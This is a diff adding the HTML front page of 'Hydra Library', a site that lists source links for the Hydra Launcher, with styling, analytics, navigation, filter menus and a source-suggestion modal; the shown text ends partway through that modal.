@@ -1,0 +1,1299 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    
+    <!-- Primary Meta Tags -->
+    <title>Hydra Library | Links for Hydra Launcher</title>
+    <meta name="title" content="Hydra Library | Links for Hydra Launcher">
+    <meta name="description" content="Hydra Library is a largest library with the source links for the Hydra Launcher. Find reliable, always up-to-date, and safe sources for the Hydra Launcher.">
+    <meta property="og:site_name" content="Links for Hydra Launcher" />
+    <meta property="og:title" content="Hydra Library | Links for Hydra Launcher" />
+    <!-- Keywords -->
+    <meta name="keywords" content="game library, source management, game repositories, safe gaming sources, game downloads, trusted sources, hydra links, hydralinks, hydra sources, hydra launcher sources, hydra launcher links, hydra launcher, hydra launcher github, hydrasources, hydralibrary, hydra library, moyase github, hydra launcher discord">
+    
+    <!-- Open Graph / Facebook -->
+    <meta property="og:type" content="website">
+    <meta property="og:url" content="https://library.hydra.wiki/library">
+    <meta property="og:title" content="Hydra Library | Links for Hydra Launcher">
+    <meta property="og:description" content="Hydra Library is a largest library with the source links for the Hydra Launcher. Find reliable, always up-to-date, and safe sources for the Hydra Launcher.">
+
+    <!-- Twitter -->
+    <meta property="twitter:card" content="summary_large_image">
+    <meta property="twitter:url" content="https://library.hydra.wiki/library">
+    <meta property="twitter:title" content="Hydra Library | Links for Hydra Launcher">
+    <meta property="twitter:description" content="Hydra Library is a largest library with the source links for the Hydra Launcher. Find reliable, always up-to-date, and safe sources for the Hydra Launcher.">
+
+    <!-- Additional SEO Meta Tags -->
+    <meta name="author" content="Moyase">
+    <meta name="application-name" content="Hydra Library">
+    <meta name="rating" content="general">
+    <meta name="mobile-web-app-capable" content="yes">
+    <meta name="apple-mobile-web-app-capable" content="yes">
+    <meta name="apple-mobile-web-app-title" content="Hydra Library">
+    
+    <!-- Canonical URL -->
+    <link rel="canonical" href="https://library.hydra.wiki/library">
+
+    <!-- Robots -->
+    <meta name="robots" content="index, follow">
+    <meta name="googlebot" content="index, follow">
+
+    <!-- Your existing tags -->
+    <style>
+        /* Custom styles for dropdown borders */
+        .filter-section button[aria-expanded="false"] {
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            padding: 0.75rem; /* p-3 equivalent */
+            margin-bottom: 0; /* Remove mb-4 when collapsed */
+        }
+        .filter-section button[aria-expanded="true"] {
+            border: 1px solid transparent;
+            padding: 0; /* Remove padding when expanded */
+            margin-bottom: 1rem; /* Add mb-4 when expanded */
+        }
+        
+        /* Hide navbar buttons on mobile and tablet except language switcher */
+        @media (max-width: 1023px) {
+            .navbar-hide-mobile {
+                display: none !important;
+            }
+            /* Override for language switcher to make it visible on mobile and tablet */
+            .language-switcher-keep-visible {
+                display: flex !important;
+            }
+        }
+        
+        /* Mobile and tablet only elements (show on mobile/tablet, hide on desktop) */
+        .navbar-mobile-only {
+            display: flex !important;
+        }
+        @media (min-width: 1024px) {
+            .navbar-mobile-only {
+                display: none !important;
+            }
+        }
+        
+        /* Small mobile screens width adjustment for cards */
+        @media (max-width: 430px) {
+            /* Override grid layout completely for mobile */
+            #sources-container {
+                display: flex !important;
+                flex-direction: column !important;
+                align-items: end !important;
+                grid-template-columns: none !important;
+                width: 100% !important;
+                box-sizing: border-box !important;
+                max-width: 100% !important;
+                padding-left: 20px !important;
+
+            }
+            
+            /* Set width for cards to fit within screen */
+            #sources-container > div,
+            .source-card {
+                width: 89% !important;
+                max-width: 100% !important;
+                margin-left: 0 !important;
+                margin-right: 0 !important;
+                box-sizing: border-box !important;
+                overflow: hidden !important;
+            }
+            
+            /* Ensure the card content stays within bounds */
+            .group.relative {
+                width: 100% !important;
+                max-width: 100% !important;
+                box-sizing: border-box !important;
+                overflow: hidden !important;
+                margin-left: 0 !important;
+                margin-right: 0 !important;
+                transform: translateX(0) !important;
+            }
+            
+            /* Ensure text content doesn't overflow */
+            h3, p {
+                max-width: 100% !important;
+                overflow: hidden !important;
+                text-overflow: ellipsis !important;
+            }
+            
+            /* Adjust status badges to prevent overflow */
+            .status-badge {
+                font-size: 10px !important;
+                padding: 2px 6px !important;
+            }
+            
+            /* Fix any potential transform issues */
+            .animate-fade-in {
+                transform: translateX(0) !important;
+            }
+        }
+         /* Small mobile screens width adjustment for cards */
+        @media (max-width: 390px) {
+            /* Override grid layout completely for mobile */
+            #sources-container {
+                display: flex !important;
+                flex-direction: column !important;
+                align-items: end !important;
+                grid-template-columns: none !important;
+                width: 100% !important;
+                box-sizing: border-box !important;
+                max-width: 100% !important;
+                padding-left: 40px !important;
+
+            }
+            
+            /* Set width for cards to fit within screen */
+            #sources-container > div,
+            .source-card {
+                width: 83% !important;
+                max-width: 100% !important;
+                margin-left: 0 !important;
+                margin-right: 0 !important;
+                box-sizing: border-box !important;
+                overflow: hidden !important;
+            }
+            
+            /* Ensure the card content stays within bounds */
+            .group.relative {
+                width: 100% !important;
+                max-width: 100% !important;
+                box-sizing: border-box !important;
+                overflow: hidden !important;
+                margin-left: 0 !important;
+                margin-right: 0 !important;
+                transform: translateX(0) !important;
+            }
+            
+            /* Ensure text content doesn't overflow */
+            h3, p {
+                max-width: 100% !important;
+                overflow: hidden !important;
+                text-overflow: ellipsis !important;
+            }
+            
+            /* Adjust status badges to prevent overflow */
+            .status-badge {
+                font-size: 10px !important;
+                padding: 2px 6px !important;
+            }
+            
+            /* Fix any potential transform issues */
+            .animate-fade-in {
+                transform: translateX(0) !important;
+            }
+        }
+          /* Small mobile screens width adjustment for cards */
+        @media (max-width: 360px) {
+            /* Override grid layout completely for mobile */
+            #sources-container {
+                display: flex !important;
+                flex-direction: column !important;
+                align-items: end !important;
+                grid-template-columns: none !important;
+                width: 100% !important;
+                box-sizing: border-box !important;
+                max-width: 100% !important;
+                padding-left: 40px !important;
+
+            }
+            
+            /* Set width for cards to fit within screen */
+            #sources-container > div,
+            .source-card {
+                width: 76% !important;
+                max-width: 100% !important;
+                margin-left: 0 !important;
+                margin-right: 0 !important;
+                box-sizing: border-box !important;
+                overflow: hidden !important;
+            }
+            
+            /* Ensure the card content stays within bounds */
+            .group.relative {
+                width: 100% !important;
+                max-width: 100% !important;
+                box-sizing: border-box !important;
+                overflow: hidden !important;
+                margin-left: 0 !important;
+                margin-right: 0 !important;
+                transform: translateX(0) !important;
+            }
+            
+            /* Ensure text content doesn't overflow */
+            h3, p {
+                max-width: 100% !important;
+                overflow: hidden !important;
+                text-overflow: ellipsis !important;
+            }
+            
+            /* Adjust status badges to prevent overflow */
+            .status-badge {
+                font-size: 10px !important;
+                padding: 2px 6px !important;
+            }
+            
+            /* Fix any potential transform issues */
+            .animate-fade-in {
+                transform: translateX(0) !important;
+            }
+        }
+        
+    </style>
+    <script>
+        // Clear cache and force reload on first visit
+        if (!localStorage.getItem('cacheCleared')) {
+            // Clear all caches
+            if ('caches' in window) {
+                caches.keys().then(function(names) {
+                    for (let name of names) caches.delete(name);
+                });
+            }
+            // Set a flag to prevent clearing on every page load
+            localStorage.setItem('cacheCleared', 'true');
+            // Force reload the page to ensure fresh content
+            window.location.reload(true);
+        }
+    </script>
+    
+    <!-- Favicon -->
+    <link rel="icon" href="/favicon_48x48.png" type="image/png">
+    <link rel="icon" type="image/png" sizes="32x32" href="/HydraLibrary/favicon/favicon_32x32.png">
+    <link rel="icon" type="image/png" sizes="16x16" href="/HydraLibrary/favicon/favicon_16x16.png">
+    <link rel="shortcut icon" href="/HydraLibrary/favicon/favicon.png">
+    <link rel="apple-touch-icon" sizes="180x180" href="/HydraLibrary/favicon/favicon.png">
+    <meta name="msapplication-TileImage" content="/favicon/favicon.png">
+    <meta name="msapplication-TileColor" content="#10b981">
+    <meta name="theme-color" content="#10b981">
+    
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.2/css/all.min.css" crossorigin="anonymous" referrerpolicy="no-referrer" />
+    <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+    <meta name="google-site-verification" content="IfxfsGr1vBDzJvp2_bhiKfrV6BN_kxRM56eMbKQ-r-4" />
+    <!-- Google tag (gtag.js) -->
+    <!-- Google tag (gtag.js) -->
+    <script async src="https://www.googletagmanager.com/gtag/js?id=G-TMMPJ1FL95"></script>
+    <script>
+        window.dataLayer = window.dataLayer || [];
+        function gtag(){dataLayer.push(arguments);}
+        gtag('js', new Date());
+
+        gtag('config', 'G-TMMPJ1FL95');
+    </script>
+
+    
+  <script type="module" crossorigin src="/HydraLibrary/assets/library-zMh0eoFf.js"></script>
+  <link rel="modulepreload" crossorigin href="/HydraLibrary/assets/index-C2MPDDHe.js">
+  <link rel="modulepreload" crossorigin href="/HydraLibrary/assets/firebase-connection-CDEBFsyt.js">
+  <link rel="modulepreload" crossorigin href="/HydraLibrary/assets/changelog-notification-DE8L6ccS.js">
+  <link rel="stylesheet" crossorigin href="/HydraLibrary/assets/library-Bpiuvs2l.css">
+</head>
+<body class="bg-gradient-to-br from-gray-900 to-black min-h-screen flex flex-col text-gray-100">
+    
+    <!-- Preloader -->
+    <div id="preloader" class="fixed inset-0 z-[9999] bg-[#0A0A0A] transition-all duration-700 ease-in-out">
+        <!-- Particle Canvas -->
+        <canvas id="particleCanvas" class="absolute inset-0 w-full h-full"></canvas>
+        
+        <div class="absolute top-1/2 left-1/2 transform -translate-x-1/2 -translate-y-1/2" style="width: 400px;">
+            <!-- Content container -->
+            <div class="relative bg-black/40 backdrop-blur-md border border-white/5 rounded-2xl p-6 transition-all duration-700 ease-in-out">
+                <div class="flex items-center gap-6">
+                    
+                    
+                    <!-- Text and Progress -->
+                    <div class="flex-1">
+                        <!-- Loading text -->
+                        <div class="mb-4">
+                            <div class="loading-text-container">
+                                <div class="loading-text-slider">
+                                    <h2 class="text-xl font-medium text-white">Carregando...</h2>
+                                    <h2 class="text-xl font-medium text-white">Loading...</h2>
+                                    <h2 class="text-xl font-medium text-white">Загрузка...</h2>
+                                </div>
+                            </div>
+                        </div>
+                        
+                        <!-- Progress bar -->
+                        <div class="relative">
+                            <div class="flex items-center justify-between mb-2">
+                                <span class="text-white/50 text-sm">Progress</span>
+                                <span class="loading-percentage text-sm font-medium text-emerald-400">0%</span>
+                            </div>
+                            <div class="h-1 w-full bg-white/5 rounded-full overflow-hidden">
+                                <div class="loading-progress h-full w-0 bg-gradient-to-r from-emerald-500 via-emerald-400 to-emerald-500 rounded-full transition-all duration-300 ease-out"></div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <style>
+    @keyframes fade-in {
+        from { opacity: 0; transform: translateY(10px); }
+        to { opacity: 1; transform: translateY(0); }
+    }
+
+    @keyframes slideText {
+        0%, 25% {
+            transform: translateY(0);
+        }
+        33%, 58% {
+            transform: translateY(-40px);
+        }
+        66%, 91% {
+            transform: translateY(-80px);
+        }
+        100% {
+            transform: translateY(0);
+        }
+    }
+
+    /* Add animation classes */
+    .animate-fade-in {
+        animation: fade-in 0.5s ease-out forwards;
+    }
+
+    /* Add preloader specific styles */
+    .preloading {
+        overflow: hidden;
+    }
+
+    #preloader {
+        opacity: 1;
+        visibility: visible;
+        transform: scale(1);
+        transition: all 0.7s ease-in-out;
+    }
+
+    #preloader.hiding {
+        opacity: 0;
+        transform: scale(1.1);
+    }
+
+    .loading-progress {
+        transition: width 0.3s ease-out;
+    }
+
+    .loading-text-container {
+        height: 40px;
+        overflow: hidden;
+        position: relative;
+    }
+
+    .loading-text-slider {
+        position: absolute;
+        width: 100%;
+        animation: slideText 6s infinite ease-in-out;
+    }
+
+    .loading-text-slider h2 {
+        height: 40px;
+        line-height: 40px;
+        margin: 0;
+        padding: 0;
+    }
+
+    #particleCanvas {
+        pointer-events: none;
+    }
+    </style>
+
+    <!-- Cookie Consent -->
+    <div id="cookie-consent" 
+         class="fixed bottom-0 left-0 right-0 bg-black/95 border-t border-white/5 
+                transform translate-y-full transition-transform duration-300 z-50 hidden">
+        <div class="max-w-7xl mx-auto px-4 py-4 hidden">
+            <div class="flex flex-col sm:flex-row items-start sm:items-center justify-between gap-4">
+                <p class="text-white/70 text-sm" data-i18n="cookies.message">
+                    We use cookies to track source usage and improve your experience.
+                </p>
+                <div class="flex items-center gap-3">
+                    <button id="reject-cookies"
+                            class="px-4 py-2 text-sm text-white/50 hover:text-white/70 
+                                   transition-colors duration-200"
+                            data-i18n="cookies.reject">
+                        Reject All
+                    </button>
+                    <button id="accept-cookies"
+                            class="px-4 py-2 rounded-lg bg-emerald-500/10 border border-emerald-500/20 
+                                   text-emerald-400 hover:bg-emerald-500/20 transition-all duration-200 
+                                   text-sm"
+                            data-i18n="cookies.accept">
+                        Accept All
+                    </button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Header -->
+    <header class="border-b border-white/5 backdrop-blur-sm bg-black/30 sticky top-0 z-50">
+        <div class="max-w-[1920px] w-full mx-auto px-4 py-3">
+            <nav class="flex items-center justify-between">
+                <div class="flex items-center gap-4">
+                    <a href="./" class="flex items-center gap-2 hover:opacity-80 transition-opacity">
+                        <i class="fas fa-book text-emerald-500 text-2xl"></i>
+                        <h1 class="hidden sm:block text-lg md:text-xl font-medium" data-i18n="header.title">Hydra Library</h1>
+                    </a>
+                    <a href="./search.html" class="navbar-hide-mobile flex items-center gap-2 px-3 py-1.5 rounded-lg bg-white/5 border border-white/10 text-white/70 hover:bg-white/10 transition-all duration-200">
+                        <i class="fas fa-search text-sm"></i>
+                        <span class="lg:inline text-sm">Search Games</span>
+                    </a>
+                    <a href="https://hydralibrary.featurebase.app/changelog" class="navbar-hide-mobile flex items-center gap-2 px-3 py-1.5 rounded-lg bg-emerald-500/10 border border-emerald-500/20 text-emerald-400 hover:bg-emerald-500/20 transition-all duration-200 relative">
+                        <i class="fas fa-clock-rotate-left text-sm"></i>
+                        <span class="hidden lg:inline text-sm">Changelog</span>
+                    </a>
+                </div>
+                <div class="flex items-center gap-2 md:gap-4 justify-end flex-1 max-w-[800px] ml-4">
+                    <!-- Language Switcher -->
+                    <div class="relative shrink-0 navbar-hide-mobile language-switcher-keep-visible">
+                        <button id="language-switcher" 
+                                type="button"
+                                class="w-[42px] lg:w-auto px-3 py-2 rounded-lg bg-white/5 border border-white/10 
+                                       text-white/70 hover:bg-white/10 transition-all duration-200
+                                       flex items-center gap-1.5 text-sm">
+                            <i class="fas fa-globe"></i>
+                            <span class="hidden lg:inline">English</span>
+                        </button>
+                        <div id="language-dropdown" 
+                             class="absolute top-full mt-1 z-[100] hidden
+                                    bg-[#111]/90 backdrop-blur-sm border border-white/5 
+                                    rounded-lg overflow-hidden w-[120px] sm:w-[100px]
+                                    shadow-lg shadow-black/50">
+                            <button type="button" 
+                                    class="w-full px-3 py-2 text-sm text-white/70 hover:bg-white/10 
+                                           transition-all duration-200 text-left" 
+                                    data-lang="en">
+                                <span class="flex items-center gap-2">
+                                    <i class="fas fa-globe text-xs"></i>
+                                    <span>English</span>
+                                </span>
+                            </button>
+                            <button type="button" 
+                                    class="w-full px-3 py-2 text-sm text-white/70 hover:bg-white/10 
+                                           transition-all duration-200 text-left" 
+                                    data-lang="ru">
+                                <span class="flex items-center gap-2">
+                                    <i class="fas fa-globe text-xs"></i>
+                                    <span>Русский</span>
+                                </span>
+                            </button>
+                            <button type="button" 
+                                    class="w-full px-4 py-2 text-sm text-white/70 hover:bg-white/10 
+                                           transition-all duration-200 text-left" 
+                                    data-lang="pt-br">
+                                <span class="flex items-center gap-2">
+                                    <i class="fas fa-globe text-xs"></i>
+                                    <span>Português</span>
+                                </span>
+                            </button>
+                        </div>
+                    </div>
+                    <div class="relative w-full min-w-[200px] max-w-[280px] lg:max-w-[320px] md:max-w-[400px] xl:max-w-[500px] flex-1">
+                        <input type="text" 
+                               id="search" 
+                               placeholder="Search" 
+                               class="w-full bg-black/20 border border-white/5 rounded-lg 
+                                      px-3 lg:px-4 py-1.5 lg:py-2 
+                                      text-sm lg:text-base text-white/70 placeholder-white/40 
+                                      focus:outline-none focus:border-emerald-500/20 
+                                      focus:bg-black/30 transition-colors"
+                               data-i18n-placeholder="header.searchMobile"
+                               data-i18n-placeholder-desktop="header.search">
+                        <i class="fas fa-search absolute right-4 top-1/2 -translate-y-1/2 
+                                 text-white/40 pointer-events-none text-sm"></i>
+                    </div>
+                    <div class="flex items-center gap-2 shrink-0 ml-2 whitespace-nowrap">
+                        <!-- Mobile Menu Button (moved to right side, hidden on desktop) -->
+                        <button id="mobile-menu-btn" class="flex items-center justify-center w-10 h-10 rounded-lg bg-white/5 border border-white/10 text-white/70 hover:bg-white/10 transition-all duration-200 navbar-mobile-only">
+                            <i class="fas fa-bars"></i>
+                        </button>
+                        <a href="./about.html"
+                            class="navbar-hide-mobile px-3 py-2 lg:px-4 rounded-lg bg-white/5 border border-white/10 
+                                   text-white/70 hover:bg-white/10 transition-all duration-200
+                                   flex items-center justify-center lg:justify-start gap-1.5 text-sm shrink-0">
+                            <i class="fas fa-info-circle"></i>
+                            <span class="hidden lg:inline" data-i18n="header.about">About</span>
+                        </a>
+                        
+                        </button>
+                        <button id="suggest-btn" 
+                            class="navbar-hide-mobile w-8 h-8 lg:w-auto lg:h-auto lg:px-4 lg:py-2 rounded-lg 
+                                   bg-emerald-500/10 border border-emerald-500/20 
+                                   text-emerald-400 hover:bg-emerald-500/20 
+                                   transition-all duration-200 
+                                   flex items-center justify-center lg:gap-2 text-xs lg:text-sm whitespace-nowrap">
+                            <i class="fas fa-plus"></i>
+                            <span class="hidden lg:inline" data-i18n="header.suggest">Suggest Source</span>
+                        </button>
+                    </div>
+                </div>
+            </nav>
+        </div>
+    </header>
+    
+    <!-- Mobile Menu -->
+    <div id="mobile-menu" class="fixed inset-0 bg-black/90 backdrop-blur-sm z-50 hidden">
+        <div class="h-full flex flex-col">
+            <!-- Mobile Menu Header -->
+            <div class="border-b border-white/5 py-3 px-4">
+                <div class="flex items-center justify-between">
+                    <div class="flex items-center gap-2">
+                        <i class="fas fa-book text-emerald-500 text-2xl"></i>
+                        <h1 class="text-lg font-medium text-white" data-i18n="header.title">Hydra Library</h1>
+                    </div>
+                    <button id="close-mobile-menu" class="w-10 h-10 flex items-center justify-center rounded-lg bg-white/5 border border-white/10 text-white/70 hover:bg-white/10 transition-all duration-200">
+                        <i class="fas fa-times"></i>
+                    </button>
+                </div>
+            </div>
+            
+            <!-- Mobile Menu Content -->
+            <div class="flex-1 overflow-y-auto py-6 px-4">
+                <div class="space-y-4">
+                    <a href="./search.html" class="flex items-center gap-3 px-4 py-3 rounded-lg bg-white/5 border border-white/10 text-white/70 hover:bg-white/10 transition-all duration-200">
+                        <i class="fas fa-search"></i>
+                        <span data-i18n="header.search">Search</span>
+                    </a>
+                    <a href="./about.html" class="flex items-center gap-3 px-4 py-3 rounded-lg bg-white/5 border border-white/10 text-white/70 hover:bg-white/10 transition-all duration-200">
+                        <i class="fas fa-info-circle"></i>
+                        <span data-i18n="header.about">About</span>
+                    </a>
+                    <button id="mobile-suggest-btn" class="w-full flex items-center gap-3 px-4 py-3 rounded-lg bg-emerald-500/10 border border-emerald-500/20 text-emerald-400 hover:bg-emerald-500/20 transition-all duration-200">
+                        <i class="fas fa-plus"></i>
+                        <span data-i18n="header.suggest">Suggest Source</span>
+                    </button>
+                    <a href="https://hydralibrary.featurebase.app/changelog" class="flex items-center gap-3 px-4 py-3 rounded-lg bg-emerald-500/10 border border-emerald-500/20 text-emerald-400 hover:bg-emerald-500/20 transition-all duration-200">
+                        <i class="fas fa-clock-rotate-left"></i>
+                        <span>Changelog</span>
+                    </a>
+                    <a href="https://t.me/hydracommunityru" class="flex items-center gap-3 px-4 py-3 rounded-lg bg-emerald-500/10 border border-emerald-500/20 text-emerald-400 hover:bg-emerald-500/20 transition-all duration-200">
+                        <i class="fab fa-telegram"></i>
+                        <span>Telegram(RU)</span>
+                    </a>
+                    
+                    <!-- Source Status Dropdown in Mobile Menu -->
+                    <div class="mt-4 pt-4 border-t border-white/5">
+                        <h2 class="text-l font-semibold mb-3 text-white/90">Sorting</h2>
+                        <div class="w-full px-4 py-3 rounded-lg bg-white/5 border border-white/10 text-white/70 hover:bg-white/10 transition-all duration-200">
+                            <div class="flex items-center justify-between cursor-pointer" id="mobile-status-toggle">
+                                <div class="flex items-center gap-3">
+                                    <i class="fas fa-shield"></i>
+                                    <span data-i18n="filters.status.title">Source Status</span>
+                                </div>
+                                <i class="fas fa-chevron-down transition-transform duration-200" id="mobile-status-chevron"></i>
+                            </div>
+                            <div class="mt-3 space-y-2 hidden" id="mobile-status-dropdown">
+                                <button class="status-filter-btn w-full" data-status="Trusted">
+                                    <div class="flex items-center gap-3 p-2.5 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                        <div class="w-8 h-8 rounded-lg bg-emerald-500/10 border border-emerald-500/20 flex items-center justify-center">
+                                            <i class="fas fa-shield text-emerald-500 text-sm"></i>
+                                        </div>
+                                        <div class="flex items-center justify-between flex-1">
+                                            <span class="text-white/70 text-sm" data-i18n="filters.status.trusted">Trusted</span>
+                                            <span class="text-white/40">22</span>
+                                        </div>
+                                    </div>
+                                </button>
+
+                                <button class="status-filter-btn w-full" data-status="Safe For Use">
+                                    <div class="flex items-center gap-3 p-2.5 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                        <div class="w-8 h-8 rounded-lg bg-blue-500/10 border border-blue-500/20 flex items-center justify-center">
+                                            <i class="fas fa-check-circle text-blue-500 text-sm"></i>
+                                        </div>
+                                        <div class="flex items-center justify-between flex-1">
+                                            <span class="text-white/70 text-sm" data-i18n="filters.status.safeForUse">Safe For Use</span>
+                                            <span class="text-white/40">4</span>
+                                        </div>
+                                    </div>
+                                </button>
+
+                                <button class="status-filter-btn w-full" data-status="Use At Your Own Risk">
+                                    <div class="flex items-center gap-3 p-2.5 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                        <div class="w-8 h-8 rounded-lg bg-red-500/10 border border-red-500/20 flex items-center justify-center">
+                                            <i class="fas fa-exclamation-triangle text-red-500 text-sm"></i>
+                                        </div>
+                                        <div class="flex items-center justify-between flex-1">
+                                            <span class="text-white/70 text-sm" data-i18n="filters.status.useAtOwnRisk">Use At Your Own Risk</span>
+                                            <span class="text-white/40">2</span>
+                                        </div>
+                                    </div>
+                                </button>
+                            </div>
+                        </div>
+                    </div>
+                    
+                    <!-- Sort Sources Dropdown in Mobile Menu -->
+                    <div class="mt-2">
+                        <div class="w-full px-4 py-3 rounded-lg bg-white/5 border border-white/10 text-white/70 hover:bg-white/10 transition-all duration-200">
+                            <div class="flex items-center justify-between cursor-pointer" id="mobile-sorting-toggle">
+                                <div class="flex items-center gap-3">
+                                    <i class="fas fa-sort"></i>
+                                    <span data-i18n="filters.sort.title">Sort Sources</span>
+                                </div>
+                                <i class="fas fa-chevron-down transition-transform duration-200" id="mobile-sorting-chevron"></i>
+                            </div>
+                            <div class="mt-3 space-y-2 hidden" id="mobile-sorting-dropdown">
+                                <button class="sort-option w-full px-4 py-2 text-left text-xs text-white/70 hover:bg-white/10 transition-colors duration-200 flex items-center gap-2 rounded-lg border border-white/5 bg-black/20" data-sort="hot">
+                                    <i class="fas fa-fire text-[10px] text-red-500"></i>
+                                    <span class="text-white/70 text-sm" data-i18n="filters.sort.hot">Hot (24h)</span>
+                                </button>
+                                <button class="sort-option w-full px-4 py-2 text-left text-xs text-white/70 hover:bg-white/10 transition-colors duration-200 flex items-center gap-2 rounded-lg border border-white/5 bg-black/20" data-sort="new">
+                                    <i class="fas fa-star text-[10px] text-amber-500"></i>
+                                    <span class="text-white/70 text-sm" data-i18n="filters.sort.new">New</span>
+                                </button>
+                                <button class="sort-option w-full px-4 py-2 text-left text-xs text-white/70 hover:bg-white/10 transition-colors duration-200 flex items-center gap-2 rounded-lg border border-white/5 bg-black/20" data-sort="most-copies">
+                                    <i class="fas fa-copy text-[10px] text-emerald-500"></i>
+                                    <span class="text-white/70 text-sm" data-i18n="filters.sort.mostCopies">Most Copies</span>
+                                </button>
+                                <button class="sort-option w-full px-4 py-2 text-left text-xs text-white/70 hover:bg-white/10 transition-colors duration-200 flex items-center gap-2 rounded-lg border border-white/5 bg-black/20" data-sort="most-installs">
+                                    <i class="fas fa-download text-[10px] text-emerald-500"></i>
+                                    <span class="text-white/70 text-sm" data-i18n="filters.sort.mostInstalls">Most Installs</span>
+                                </button>
+                                <button class="sort-option w-full px-4 py-2 text-left text-xs text-white/70 hover:bg-white/10 transition-colors duration-200 flex items-center gap-2 rounded-lg border border-white/5 bg-black/20" data-sort="top-rated">
+                                    <i class="fas fa-star text-[10px] text-amber-400"></i>
+                                    <span class="text-white/70 text-sm" data-i18n="filters.sort.topRated">Top Rated</span>
+                                </button>
+                            </div>
+                        </div>
+                    </div>
+                    
+                    <!-- Games Count Dropdown in Mobile Menu -->
+                    <div class="mt-2">
+                        
+                        <div class="w-full px-4 py-3 rounded-lg bg-white/5 border border-white/10 text-white/70 hover:bg-white/10 transition-all duration-200">
+                            <div class="flex items-center justify-between cursor-pointer" id="mobile-games-count-toggle">
+                                <div class="flex items-center gap-3">
+                                    <i class="fas fa-gamepad"></i>
+                                    <span data-i18n="filters.gamesCount.title">Games Count</span>
+                                </div>
+                                <i class="fas fa-chevron-down transition-transform duration-200" id="mobile-games-count-chevron"></i>
+                            </div>
+                            <div class="mt-3 space-y-2 hidden" id="mobile-games-count-dropdown">
+                                <button class="games-filter-btn w-full" data-min="0" data-max="999">
+                                    <div class="flex items-center gap-2 p-2 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                        <span class="text-white/90 text-sm" data-i18n="filters.gamesCount.range1">0-999</span>
+                                        <div class="flex-1 h-1 bg-white/5 rounded-full overflow-hidden">
+                                            <div class="h-full w-0 bg-emerald-500/50 rounded-full"></div>
+                                        </div>
+                                        <span class="text-white/40 text-xs">0</span>
+                                    </div>
+                                </button>
+
+                                <button class="games-filter-btn w-full" data-min="1000" data-max="4999">
+                                    <div class="flex items-center gap-2 p-2 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                        <span class="text-white/90 text-sm" data-i18n="filters.gamesCount.range2">1000-4999</span>
+                                        <div class="flex-1 h-1 bg-white/5 rounded-full overflow-hidden">
+                                            <div class="h-full w-0 bg-emerald-500/50 rounded-full"></div>
+                                        </div>
+                                        <span class="text-white/40 text-xs">4</span>
+                                    </div>
+                                </button>
+
+                                <button class="games-filter-btn w-full" data-min="5000" data-max="9999">
+                                    <div class="flex items-center gap-2 p-2 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                        <span class="text-white/90 text-sm" data-i18n="filters.gamesCount.range3">5000-9999</span>
+                                        <div class="flex-1 h-1 bg-white/5 rounded-full overflow-hidden">
+                                            <div class="h-full w-0 bg-emerald-500/50 rounded-full"></div>
+                                        </div>
+                                        <span class="text-white/40 text-xs">5</span>
+                                    </div>
+                                </button>
+
+                                <button class="games-filter-btn w-full" data-min="10000" data-max="999999">
+                                    <div class="flex items-center gap-2 p-2 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                        <span class="text-white/90 text-sm" data-i18n="filters.gamesCount.range4">10000+</span>
+                                        <div class="flex-1 h-1 bg-white/5 rounded-full overflow-hidden">
+                                            <div class="h-full w-0 bg-emerald-500/50 rounded-full"></div>
+                                        </div>
+                                        <span class="text-white/40 text-xs">0</span>
+                                    </div>
+                                </button>
+                            </div>
+                        </div>
+                    </div>
+                    
+                    <!-- Language switcher removed from mobile menu - now using navbar language switcher -->
+                </div>
+            </div>
+        </div>
+    </div>
+    
+    <!-- Suggest Modal -->
+    <div id="suggest-modal" class="fixed inset-0 bg-black/70 backdrop-blur-sm flex items-center justify-center z-50 hidden">
+        <div class="bg-[#111]/90 border border-white/5 rounded-xl p-6 max-w-2xl mx-4 animate-fade-in">
+            <div class="flex items-start justify-between gap-4 mb-6">
+                <div class="flex items-center gap-3">
+                    <i class="fas fa-plus text-emerald-500 text-2xl"></i>
+                    <h2 class="text-xl font-medium text-white" data-i18n="suggest.title">Suggest a Source</h2>
+                </div>
+                <button id="close-suggest" class="text-white/40 hover:text-white/70 transition-colors duration-200">
+                    <i class="fas fa-times"></i>
+                </button>
+            </div>
+            <div class="space-y-4 text-white/70 text-sm leading-relaxed">
+                <p data-i18n="suggest.description">
+                    Want to add a new source to Hydra Library? You can suggest it by creating an issue on our GitHub repository.
+                </p>
+                
+                <div class="bg-red-500/10 border border-red-500/20 rounded-lg p-4 mb-4">
+                    <h3 class="text-red-400 font-medium mb-2" data-i18n="suggest.requirements.title">Important Requirements:</h3>
+                    <ul class="list-disc list-inside space-y-1">
+                        <li data-i18n="suggest.requirements.jsonOnly">Only .json file links are accepted (e.g., repack-games.com/source.json)</li>
+                        <li data-i18n="suggest.requirements.noWebsites">Website links are not accepted (e.g., repack-games.com)</li>
+                    </ul>
+                </div>
+                
+                <div class="bg-black/20 rounded-lg p-4 border border-white/5">
+                    <h3 class="text-white font-medium mb-3" data-i18n="suggest.steps.title">How to Suggest a Source:</h3>
+                    <ol class="list-decimal list-inside space-y-2">
+                        <li data-i18n="suggest.steps.visit">Visit our GitHub repository issue page</li>
+                        <li data-i18n="suggest.steps.newIssue">Click on "New Issue"</li>
+                        <li data-i18n="suggest.steps.template">Select "Source Suggestion" template</li>
+                        <li>
+                            <span data-i18n="suggest.steps.fillInfo">Fill in the required information:</span>
+                            <ul class="list-disc list-inside ml-4 mt-2 space-y-1 text-white/50">
+                                <li data-i18n="suggest.steps.sourceUrl">Source URL (.json file)</li>
